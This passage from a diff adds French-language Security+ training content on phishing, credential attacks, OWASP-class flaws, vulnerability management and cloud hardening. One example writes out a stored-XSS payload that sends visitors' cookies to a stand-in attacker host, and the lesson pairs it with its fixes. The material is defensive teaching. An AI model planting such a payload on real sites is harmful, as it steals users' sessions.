+      [
+        "Condition de course",
+        "Atomicité côté serveur"
+      ],
+      [
+        "Envois",
+        "Validation de contenu, hors racine Web"
+      ],
+      [
+        "CSRF",
+        "POST + jetons anti-CSRF sur les mutations"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "Commentaire enregistré :  <script>fetch('//evil.example/c?'+document.cookie)</script>\nLe navigateur de chaque visiteur l'exécute et envoie son cookie.\n\nCorrections :\n- Encoder la sortie : &lt;script&gt; s'affiche, ne s'exécute pas\n- Content-Security-Policy : script-src 'self'\n- Drapeaux cookie de session : HttpOnly; Secure; SameSite=Lax",
+        "explanation": "Le XSS stocké s'exécute pour quiconque voit la page. L'encodage de sortie est la correction principale ; CSP et HttpOnly limitent les dégâts si un passe.",
+        "title": "XSS stocké et sa correction"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "OWASP Top 10",
+        "url": "https://owasp.org/www-project-top-ten/"
+      },
+      {
+        "title": "Série OWASP Cheat Sheet",
+        "url": "https://cheatsheetseries.owasp.org/"
+      },
+      {
+        "title": "Anti-Phishing Working Group",
+        "url": "https://apwg.org/"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
+          "Chaque attaque sociale fabrique confiance plus urgence : les détails exacts de réunion du conseil dans l'hameçonnage, le numéro d'employé récité au support, le « service fraude » exigeant un virement instantané. La défense est toujours le même geste — terminer le contact et le rétablir par un canal que l'attaquant ne contrôle pas.",
+          "Les faits publics ne sont pas une authentification : noms, numéros et noms de managers de LinkedIn rendent le prétexte convaincant mais ne prouvent rien. La vérification du support doit reposer sur des secrets ou des rappels aux numéros au dossier. Et certaines règles doivent être absolues : les codes MFA ne se disent jamais à voix haute, à personne, pour aucune raison.",
+          "Les gestionnaires de mots de passe sont des détecteurs d'hameçonnage : le refus de remplissage sur un domaine sosie est le signal. Apprenez au personnel que le silence du gestionnaire plus une URL légèrement fausse font tout le verdict — aucune enquête supplémentaire avant de fermer l'onglet."
+        ],
+        "heading": "Confiance fabriquée : vérifier hors bande"
+      },
+      {
+        "body": [
+          "Le password spraying reste sous les seuils de verrouillage par conception — quelques tentatives par utilisateur sur des milliers d'utilisateurs. Les verrouillages de compte ne l'attraperont pas ; MFA plus limitation comportementale, si. Et tout compte authentifié pendant la fenêtre de spraying est traité comme compromis.",
+          "Des messages d'erreur distincts (« utilisateur introuvable » contre « mauvais mot de passe ») sont des oracles d'énumération de comptes alimentant l'hameçonnage ciblé. Le motif sûr : réponses ambiguës (« si un compte existe, nous lui avons écrit ») plus limitation — serviable aux utilisateurs, inutile aux attaquants.",
+          "Le credential stuffing utilise de vrais mots de passe d'autres violations : la défense est MFA plus surveillance des corpus de violations, car les mots de passe sont corrects et les verrouillages ne sauveront pas les identifiants réutilisés."
+        ],
+        "heading": "Attaques d'identifiants : au-delà des verrouillages"
+      },
+      {
+        "body": [
+          "L'injection est un échec de frontière code/données : SQL concaténé, saisie reflétée, contenu de ticket non échappé. Les corrections structurelles sont requêtes paramétrées et encodage de sortie — listes noires et échappement sont contournables. Les WAF sont des ralentisseurs, pas des corrections.",
+          "Les échecs d'autorisation (IDOR, contrôles de fonction manquants) sont les incidents « connecté mais regardant les données d'autrui » les plus courants : chaque récupération d'objet doit vérifier la propriété côté serveur. Ne faites jamais confiance au paramètre, au champ caché ou au client.",
+          "Les actions changeant l'état doivent être POST avec jetons anti-CSRF, les envois validés en contenu et stockés hors racine Web, et les analyseurs XML ne doivent pas résoudre les entités externes. Chacun est un échec de défauts sûrs — la correction rend le comportement sûr par défaut, pas une décision au cas par cas."
+        ],
+        "heading": "Failles applicatives en incidents"
+      }
+    ],
+    "overview": [
+      "L'humain et l'application sont les deux cibles les plus molles, et les attaquants travaillent les deux. Les scénarios de cette leçon sont les jugements que les défenseurs font vraiment : un e-mail parfaitement personnalisé à la directrice financière, un appel au support armé de faits LinkedIn, un formulaire de connexion qui répond « utilisateur introuvable » un peu trop serviablement, un coupon qui s'applique deux fois au double-clic. Chacun associe la technique sociale au contrôle technique qui la défait.",
+      "Cette leçon couvre les variantes d'hameçonnage (ciblé, whaling, vishing, smishing, quishing), le prétexte et la vérification au support, les attaques d'identifiants (spraying, stuffing, énumération) et les failles applicatives de classe OWASP en scénarios d'incident — injection, XSS, IDOR, XXE, SSRF, conditions de course et envois non sûrs — avec les corrections structurelles de chacune."
+    ]
+  },
+  "secplus-vuln-scenarios": {
+    "cheatSheet": [
+      [
+        "Constats de bannières",
+        "Vérifier par analyse authentifiée"
+      ],
+      [
+        "Identifiants d'analyse morts",
+        "Résultats invalides : corriger, relancer"
+      ],
+      [
+        "CVSS contre risque",
+        "Gravité ≠ exposition ; KEV départage"
+      ],
+      [
+        "Zero-day",
+        "Mesures compensatoires maintenant, correctif à la sortie"
+      ],
+      [
+        "Non corrigeable",
+        "Segment + liste blanche + exception datée"
+      ],
+      [
+        "Shadow IT",
+        "Quarantaine, identifier, intégrer ou retirer"
+      ],
+      [
+        "Divulgation",
+        "Accuser réception, valider, corriger, créditer"
+      ],
+      [
+        "Acceptation du risque",
+        "Écrite, signée, limitée dans le temps"
+      ],
+      [
+        "DNS pendant",
+        "Supprimer les enregistrements morts ; auditer continuellement"
+      ],
+      [
+        "Secrets codés en dur",
+        "Rotation + audit d'usage + analyse CI"
+      ],
+      [
+        "Bucket public + GET",
+        "Exposition + accès = violation"
+      ],
+      [
+        "Métriques vulnérabilités",
+        "MTTR des critiques exposés, vieillissement"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "Scanner : « Apache 2.4.49 traversée de chemin (CVE-2021-41773) » sur 10.0.3.7\nVérifier : curl -sI http://10.0.3.7 | grep Server\n           Server: nginx/1.24.0\nRésultat : faux positif (mauvais produit) ; documenter et régler le module",
+        "explanation": "Vérifiez avant d'escalader. Enregistrer les faux positifs et pourquoi arrête le même constat de consommer du temps chaque mois.",
+        "title": "Valider un constat de scanner"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "National Vulnerability Database",
+        "url": "https://nvd.nist.gov/"
+      },
+      {
+        "title": "FIRST — Common Vulnerability Scoring System",
+        "url": "https://www.first.org/cvss/"
+      },
+      {
+        "title": "FIRST — Exploit Prediction Scoring System (EPSS)",
+        "url": "https://www.first.org/epss/"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
+          "Les analyses non authentifiées devinent depuis les bannières ; les authentifiées vérifient depuis les gestionnaires de paquets. Traiter 4 000 correspondances de bannières en constats brûle le trimestre sur des fantômes — vérifiez la méthode de détection avant de rouvrir le travail. Et une analyse dont les identifiants ont expiré en cours est pire qu'aucune analyse : elle rapporte une confiance qu'elle n'a pas.",
+          "Les modules périmés signalent des systèmes corrigés ; la détection de version lit mal les corrections rétroportées. La discipline : reproduire le constat avec des données actuelles et authentifiées avant de planifier le travail. Recorriger un système corrigé est du pur gaspillage.",
+          "La découverte fait partie de l'analyse : 60 appareils inconnus sur une analyse signifient shadow IT, et les actifs inconnus sont non corrigés. Quarantaine d'abord sur un VLAN de découverte, identification des propriétaires, puis intégration ou retrait."
+        ],
+        "heading": "Les analyses mentent : vérifier avant de corriger"
+      },
+      {
+        "body": [
+          "CVSS mesure la vulnérabilité ; le risque la mesure dans votre environnement. Un 7,5 exposé à Internet avec exploit public prime sur un 9,8 isolé — exposition plus exploitabilité bat le chiffre. Les éléments KEV et la proximité des joyaux de la couronne départagent.",
+          "Les zero-days inversent l'ordre : sans correctif, les mesures compensatoires deviennent le correctif — restreindre les interfaces de gestion, déployer des signatures IPS, augmenter la surveillance — puis corriger à l'heure de sortie. Attendre le fournisseur sans protection n'est pas une stratégie.",
+          "Les systèmes non corrigeables (appareils médicaux, équipement industriel en fin de vie) reçoivent le traitement standard à chaque fois : segment dédié, trafic en liste blanche seulement, surveillance et exception de risque documentée avec date de revue. « On le remplacera un jour » n'est pas un contrôle."
+        ],
+        "heading": "Le risque, pas seulement la gravité"
+      },
+      {
+        "body": [
+          "La divulgation coordonnée est un contrat : accuser réception promptement, valider, corriger dans la fenêtre, créditer le chercheur. Ignorer un rapporteur de bonne foi transforme un allié en divulgation complète — et publique. Traitez les rapports externes en tests d'intrusion gratuits.",
+          "L'acceptation du risque est une décision avec paperasse et expiration : écrite, signée au bon niveau d'autorité, mesures compensatoires et date de revue. Ignorer en silence n'est pas accepter — c'est de la négligence avec un meilleur branding.",
+          "Mesurez les résultats, pas l'activité : délai moyen de remédiation des critiques exposés, vieillissement des exceptions, constats répétés. Quand les comptes de tickets fermés ont l'air excellents pendant que le MTTR grimpe, le programme optimise les gains faciles — réancrez le rapport à la direction sur des métriques pondérées par risque."
+        ],
+        "heading": "Divulgation, primes et mesure honnête"
+      }
+    ],
+    "overview": [
+      "La gestion des vulnérabilités est là où la sécurité rencontre le calendrier : chaque correctif rivalise avec la disponibilité, chaque analyse ment un peu, chaque « critique » exige du contexte. Les scénarios de cette leçon sont les décisions qu'un ingénieur sécurité prend vraiment — lequel de 4 000 constats est réel, que faire sans correctif, comment répondre à un chercheur, comment dire si le programme fonctionne vraiment.",
+      "Cette leçon couvre l'interprétation des analyses (faux positifs, authentifiée contre non authentifiée, intégrité d'analyse), la priorisation par risque (CVSS contre exposition contre exploitabilité, KEV), la réponse zero-day et systèmes non corrigeables avec mesures compensatoires, la divulgation coordonnée et les bug bounties, et les métriques qui prouvent qu'un programme de vulnérabilités fonctionne."
+    ]
+  },
+  "secplus-cloud-scenarios": {
+    "cheatSheet": [
+      [
+        "Responsabilité partagée",
+        "Fournisseur : plateforme ; vous : configuration, identité, données"
+      ],
+      [
+        "Cause de violation cloud n°1",
+        "Mauvaise configuration, pas les zero-days"
+      ],
+      [
+        "Dérive IaC",
+        "Réconcilier les hotfixes dans le code"
+      ],
+      [
+        "IAM serverless",
+        "Moindre privilège par fonction"
+      ],
+      [
+        "Conteneurs",
+        "Non-root, base minimale, images signées"
+      ],
+      [
+        "CI Kubernetes",
+        "Rôles limités à l'espace de noms, pas cluster-admin"
+      ],
+      [
+        "Service de métadonnées",
+        "IMDSv2 (jeton) bat IMDSv1"
+      ],
+      [
+        "Cloud fantôme",
+        "Aucune journalisation, aucun SSO = risque invisible"
+      ],
+      [
+        "Politique de confiance *",
+        "Porte ouverte — limiter aux principaux nommés"
+      ],
+      [
+        "Tiers inter-comptes",
+        "L'identifiant externe arrête le confused deputy"
+      ],
+      [
+        "Sauvegardes",
+        "Compte séparé + immuabilité Object Lock"
+      ],
+      [
+        "Résidence",
+        "Les contrats décident la région, pas la latence"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "aws s3api put-public-access-block --bucket reports-prod \\\n  --public-access-block-configuration \\\n  BlockPublicAcls=true,IgnorePublicAcls=true,BlockPublicPolicy=true,RestrictPublicBuckets=true\naws s3api get-bucket-policy-status --bucket reports-prod\n  { \"PolicyStatus\": { \"IsPublic\": false } }",
+        "explanation": "Block Public Access prime sur les ACL et politiques qui exposeraient le bucket. Les nouveaux buckets l'ont par défaut ; activez-le aussi au niveau du compte.",
+        "title": "Corriger un bucket S3 public"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "AWS Well-Architected Framework",
+        "url": "https://docs.aws.amazon.com/wellarchitected/latest/userguide/"
+      },
+      {
+        "title": "Microsoft Cloud Adoption Framework",
+        "url": "https://learn.microsoft.com/en-us/azure/cloud-adoption-framework/"
+      },
+      {
+        "title": "Cloud Security Alliance — Cloud Controls Matrix",
+        "url": "https://cloudsecurityalliance.org/research/cloud-controls-matrix"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
+          "La responsabilité partagée est une frontière, pas un flou : le fournisseur sécurise l'hyperviseur, le bâtiment et le service géré — vous sécurisez vos configurations, vos identités, vos données et votre code. Presque chaque violation cloud en une est une mauvaise configuration côté client : bucket public, groupe de sécurité ouvert, clé commitée.",
+          "Les garde-fous battent les conseils : SCP, politiques d'organisation et contrôles CI font du chemin sûr le défaut. Compter sur chaque ingénieur se souvenant de chaque réglage, c'est ainsi que 300 groupes de sécurité ouverts arrivent. Refus par défaut et remédiation automatisée transforment la politique en physique.",
+          "Le cloud fantôme est l'ennemi du modèle : les charges en comptes personnels n'ont ni journalisation, ni SSO, ni déprovisionnement. Ramenez-les sous l'organisation ou éteignez-les — une infrastructure invisible est une infrastructure non protégée."
+        ],
+        "heading": "Votre moitié du modèle partagé"
+      },
+      {
+        "body": [
+          "L'infrastructure en code ne fonctionne que si le code est la vérité : les hotfixes qui contournent le pipeline deviennent une dérive permanente, et le prochain déploiement surprend tout le monde. Réconciliez chaque changement dans le code, analysez-le avant application, traitez la sortie du plan en revue de sécurité.",
+          "Conteneurs et serverless échangent des serveurs contre des chaînes d'approvisionnement : images de base minimales, artefacts signés, runtimes non-root et rôles IAM par fonction. Éphémère ne signifie pas invisible — analysez les fonctions comme tout code et limitez les rôles aux API exactes appelées.",
+          "Kubernetes concentre le privilège : cluster-admin pour un bot CI est une prise permanente en attente d'un jeton fuité. Rôles limités à l'espace de noms, politiques d'admission et images signées empêchent l'orchestrateur de devenir celui de l'attaquant."
+        ],
+        "heading": "IaC, conteneurs et discipline éphémère"
+      },
+      {
+        "body": [
+          "L'identité cloud est le nouveau périmètre : politiques de confiance joker, utilisateurs IAM périmés et journalisation d'audit désactivée sont les équivalents cloud de portes ouvertes. Limitez les confiances aux principaux nommés, déprovisionnez sur événements RH, ne coupez jamais la journalisation pour économiser.",
+          "On ne protège pas ce qu'on ne peut pas énumérer : le multi-cloud sans inventaire agrégé et étiquetage cohérent, ce sont trois angles morts. Un CSPM ou CMDB à étiquetage imposé transforme l'étalement en quelque chose de défendable.",
+          "La résidence des données est décidée par contrats et régulateurs, pas la latence : quand l'accord dit UE, le choix de région est de la conformité. Le chiffrement ne prime pas sur la résidence — la loi se soucie de l'endroit où dorment les bits."
+        ],
+        "heading": "Identité, visibilité et résidence"
+      }
+    ],
+    "overview": [
+      "La sécurité cloud est la discipline de contrôler ce que vous ne possédez plus : le fournisseur possède l'hyperviseur et le bâtiment, vous possédez tout ce que vous configurez — et la mauvaise configuration est la cause de violation numéro un. Les scénarios de cette leçon sont les décisions que les ingénieurs cloud prennent vraiment — le bucket public aux téléchargements anonymes, l'état Terraform dérivé, la fonction serverless au rôle admin, la région unique qui n'est pas un plan de reprise.",
+      "Cette leçon couvre la responsabilité partagée en pratique, la discipline IaC, le durcissement des conteneurs et de Kubernetes, l'identité dans le cloud, la visibilité multi-cloud et la résidence des données. Si les decks de trivia vous ont appris le vocabulaire, ces scénarios vous apprennent les réflexes."
     ]
   }
 };
